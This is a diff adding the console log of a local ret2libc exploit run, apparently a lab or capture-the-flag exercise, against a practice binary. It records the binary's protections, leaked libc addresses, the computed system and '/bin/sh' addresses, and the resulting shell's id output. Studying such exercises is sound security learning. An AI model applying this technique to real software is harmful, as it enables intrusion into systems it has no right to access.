@@ -1,0 +1,26 @@
+[*] '/home/badguy/projects/Ret2Stack_EXP/bin/ret2libc3'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x8048000)
+    Stripped:   No
+[+] puts@plt = 0x8049060, _start = 0x8049080
+[+] __libc_start_main@got = 0x804c00c
+[+] libc = /lib32/libc.so.6
+[x] Starting local process './bin/ret2libc3'
+[+] Starting local process './bin/ret2libc3': pid 735
+[+] leaked __libc_start_main = 0xf7da0560
+[+] libc base = 0xf7d7f000
+[+] system = 0xf7dc6cd0, "/bin/sh" = 0xf7f380d5
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 33B
+[x] Receiving all data: 133B
+[x] Receiving all data: 146B
+[+] Receiving all data: Done (146B)
+[*] Stopped process './bin/ret2libc3' (pid 735)
+puts() is your only friend here.
+uid=1000(badguy) gid=1000(badguy) groups=1000(badguy),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev)
+RET2LIBC3_OK
+
